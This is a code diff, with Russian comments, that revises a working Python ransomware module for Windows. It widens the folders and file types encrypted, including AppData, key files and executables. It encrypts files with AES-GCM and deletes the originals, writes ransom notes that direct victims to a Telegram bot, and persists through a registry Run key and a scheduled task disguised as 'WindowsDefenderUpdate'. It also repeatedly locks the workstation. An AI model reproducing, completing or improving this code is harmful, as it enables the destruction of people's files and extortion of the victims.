@@ -1,11 +1,10 @@
 import os
 import sys
-import json
-import base64
-import threading
-import subprocess
 import ctypes
 import winreg
+import threading
+import subprocess
+import time
 from pathlib import Path
 from Crypto.Cipher import AES
 from Crypto.Random import get_random_bytes
@@ -15,48 +14,108 @@ EXT = ".pdr"
 NOTE = "READ_ME_PDR.txt"
 DESKTOP_WALL = "pdr_wallpaper.bmp"
 
-TARGET_DIRS = [
-    lambda: Path.home() / "Desktop",
-    lambda: Path.home() / "Documents",
-    lambda: Path.home() / "Downloads",
-    lambda: Path.home() / "Pictures",
-    lambda: Path.home() / "Music",
-    lambda: Path.home() / "Videos",
-    lambda: Path.home() / "OneDrive",
-]
+# ---------- лимиты ----------
+MAX_FILE_SIZE = 1024 * 1024 * 1024   # 1 GB
+MIN_FILE_SIZE = 64                    # мелочь не трогаем
+
+# ---------- целевые папки ----------
+def _user_dirs() -> list[Path]:
+    out = []
+    home = Path.home()
+    for name in ("Desktop", "Documents", "Downloads", "Pictures",
+                 "Music", "Videos", "OneDrive", "Favorites", "Contacts"):
+        p = home / name
+        if p.exists():
+            out.append(p)
+    # AppData для профилей браузеров/мессенджеров
+    for env in ("APPDATA", "LOCALAPPDATA"):
+        b = os.getenv(env)
+        if b:
+            out.append(Path(b))
+    return out
+
+# ---------- расширения ----------
 TARGET_EXTS = {
+    # документы
     ".doc", ".docx", ".xls", ".xlsx", ".ppt", ".pptx", ".pdf", ".txt",
-    ".rtf", ".odt", ".jpg", ".jpeg", ".png", ".gif", ".bmp", ".mp3",
-    ".mp4", ".avi", ".mkv", ".zip", ".rar", ".7z", ".tar", ".gz",
-    ".db", ".sqlite", ".psd", ".ai", ".svg", ".cpp", ".py", ".js",
-    ".java", ".cs", ".php", ".rb", ".go", ".rs", ".key", ".pem", ".crt",
+    ".rtf", ".odt", ".ods", ".odp", ".csv", ".epub",
+    # медиа
+    ".jpg", ".jpeg", ".png", ".gif", ".bmp", ".tiff", ".raw", ".heic",
+    ".mp3", ".wav", ".flac", ".aac", ".ogg",
+    ".mp4", ".avi", ".mkv", ".mov", ".wmv", ".flv",
+    # архивы
+    ".zip", ".rar", ".7z", ".tar", ".gz", ".bz2", ".xz",
+    # базы
+    ".db", ".sqlite", ".sql", ".mdb", ".accdb",
+    # код / конфиги
+    ".py", ".js", ".ts", ".java", ".cs", ".cpp", ".h", ".hpp", ".php",
+    ".rb", ".go", ".rs", ".swift", ".kt", ".json", ".yaml", ".yml",
+    ".xml", ".ini", ".cfg", ".toml", ".env",
+    # ключи
+    ".key", ".pem", ".crt", ".pfx", ".p12", ".asc", ".gpg",
+    # дизайн
+    ".psd", ".ai", ".svg", ".fig", ".xd", ".sketch",
+    # exe / dll / msi (в пользовательских папках)
+    ".exe", ".dll", ".msi", ".bat", ".cmd", ".ps1", ".vbs",
 }
+
+# ---------- исключения ----------
+_EXCLUDE_NAMES = {
+    "pdr.exe", "winlogon.exe", "explorer.exe",
+    "ntdll.dll", "kernel32.dll", "user32.dll", "advapi32.dll",
+}
+
+_EXCLUDE_DIRS = {
+    "windows", "winsxs", "system32", "syswow64",
+    "program files", "program files (x86)", "programdata",
+    "microsoft", "windows defender",
+}
+
+def _is_excluded(path: Path) -> bool:
+    if path.name.lower() in _EXCLUDE_NAMES:
+        return True
+    parts = {p.lower() for p in path.parts}
+    if parts & _EXCLUDE_DIRS:
+        return True
+    return False
 
 def _derive(key: bytes, salt: bytes) -> bytes:
     return PBKDF2(key, salt, dkLen=32, count=100_000)
 
+# ---------- шифрование ----------
 def _encrypt_file(path: Path, master: bytes) -> bool:
     try:
-        if path.suffix.lower() in ("",) or path.suffix.lower() == EXT:
+        if path.suffix.lower() == EXT:
             return False
         if path.suffix.lower() not in TARGET_EXTS:
             return False
-        if path.stat().st_size > 200 * 1024 * 1024:
+        if _is_excluded(path):
             return False
+        try:
+            st = path.stat()
+        except OSError:
+            return False
+        if st.st_size < MIN_FILE_SIZE or st.st_size > MAX_FILE_SIZE:
+            return False
+
         plaintext = path.read_bytes()
         salt = get_random_bytes(16)
         key = _derive(master, salt)
         nonce = get_random_bytes(12)
         cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
         ct, tag = cipher.encrypt_and_digest(plaintext)
+
         blob = b"PDR1" + salt + nonce + tag + ct
         enc_path = path.with_suffix(path.suffix + EXT)
         enc_path.write_bytes(blob)
         path.unlink()
         return True
+    except (PermissionError, OSError, MemoryError):
+        return False
     except Exception:
         return False
 
+# ---------- расшифровка ----------
 def _decrypt_file(path: Path, master: bytes) -> bool:
     try:
         if path.suffix.lower() != EXT:
@@ -74,10 +133,9 @@ def _decrypt_file(path: Path, master: bytes) -> bool:
     except Exception:
         return False
 
+# ---------- wallpaper ----------
 def _wallpaper():
-    """paint the screen black with a note"""
     try:
-        # minimal BMP — solid black 1920x1080
         w, h = 1920, 1080
         row = b"\x00" * (w * 3)
         pad = (4 - (w * 3) % 4) % 4
@@ -97,13 +155,9 @@ def _wallpaper():
     except Exception:
         pass
 
+# ---------- lock ----------
 def _lock_screen_block():
-    """kill common escape hatches + respawn loop"""
-    for proc in ("explorer.exe", "taskmgr.exe", "cmd.exe", "powershell.exe", "regedit.exe"):
-        os.system(f"taskkill /f /im {proc} >nul 2>&1")
-    # infinite respawn of lock window in background thread
     def _loop():
-        import time
         while True:
             try:
                 ctypes.windll.user32.LockWorkStation()
@@ -112,32 +166,25 @@ def _lock_screen_block():
             time.sleep(2)
     threading.Thread(target=_loop, daemon=True).start()
 
-def _note(path: Path, hwid: str, bot: str):
+def _note(path: Path, hwid: str, bot: str, password: str):
     text = (
         "=========================================\n"
         "  YOUR FILES ARE ENCRYPTED — PDR\n"
         "=========================================\n\n"
         f"HWID: {hwid}\n\n"
         "All your documents, photos and databases\n"
-        "have been encrypted with AES-256-GCM.\n"
-        "The decryption key is stored on a remote\n"
-        "server and can only be released via the\n"
-        "Telegram bot below.\n\n"
+        "have been encrypted with AES-256-GCM.\n\n"
+        "TO DECRYPT:\n"
+        "1. Download wirisMD\n"
+        f"2. Open it, enter password: {password}\n"
+        "3. Select the folder, click Decrypt\n\n"
         f"Bot: @{bot}\n\n"
-        "Open the bot, send your HWID, then follow\n"
-        "the instructions. Do not modify or delete\n"
-        "any .pdr files — that will destroy your\n"
-        "chance of recovery.\n"
+        "Do not modify .pdr files — that will\n"
+        "destroy your chance of recovery.\n"
     )
-    note = path / NOTE
-    note.write_text(text, encoding="utf-8")
-    try:
-        ctypes.windll.user32.SystemParametersInfoW(
-            20, 0, str(Path(os.getenv("TEMP", "C:\\")) / DESKTOP_WALL), 3
-        )
-    except Exception:
-        pass
+    (path / NOTE).write_text(text, encoding="utf-8")
 
+# ---------- persistence ----------
 def _persist(script_path: Path):
     try:
         with winreg.OpenKey(winreg.HKEY_CURRENT_USER,
@@ -148,48 +195,44 @@ def _persist(script_path: Path):
         pass
     try:
         task = f'schtasks /Create /TN "WindowsDefenderUpdate" /TR "\"{script_path}\"" /SC ONLOGON /RL HIGHEST /F'
-        os.system(task)
+        subprocess.run(task, shell=True, capture_output=True)
     except Exception:
         pass
 
-def run(master_key: bytes, hwid: str, bot_username: str, work_dir: Path) -> dict:
-    """encrypt everything, drop notes, persist, lock screen"""
-    stats = {"encrypted": 0, "notes": 0}
-    for td in TARGET_DIRS:
-        try:
-            root = td()
-        except Exception:
-            continue
+def _self_script() -> Path:
+    if getattr(sys, "frozen", False):
+        return Path(sys.executable)
+    return Path(sys.argv[0]).resolve()
+
+# ---------- RUN ----------
+def run(master_key: bytes, hwid: str, bot_username: str, work_dir: Path,
+        password: str = "") -> dict:
+    stats = {"encrypted": 0, "notes": 0, "errors": 0}
+    for root in _user_dirs():
         if not root.exists():
             continue
-        for path in root.rglob("*"):
-            if not path.is_file():
-                continue
-            if _encrypt_file(path, master_key):
-                stats["encrypted"] += 1
-        _note(root, hwid, bot_username)
-        stats["notes"] += 1
-    # also encrypt the working dir's own produced zip (if any) — no, skip
-    # persist
+        try:
+            for path in root.rglob("*"):
+                if not path.is_file():
+                    continue
+                if _encrypt_file(path, master_key):
+                    stats["encrypted"] += 1
+        except Exception:
+            stats["errors"] += 1
+        try:
+            _note(root, hwid, bot_username, password)
+            stats["notes"] += 1
+        except Exception:
+            pass
     _persist(_self_script())
     _wallpaper()
     _lock_screen_block()
     return stats
 
-def _self_script() -> Path:
-    """location of the currently running frozen binary / script"""
-    if getattr(sys, "frozen", False):
-        return Path(sys.executable)
-    return Path(sys.argv[0]).resolve()
-
-# ---- decrypt (called by bot) ----
+# ---------- decrypt all ----------
 def decrypt_all(master_key: bytes) -> int:
     count = 0
-    for td in TARGET_DIRS:
-        try:
-            root = td()
-        except Exception:
-            continue
+    for root in _user_dirs():
         if not root.exists():
             continue
         for path in root.rglob(f"*{EXT}"):
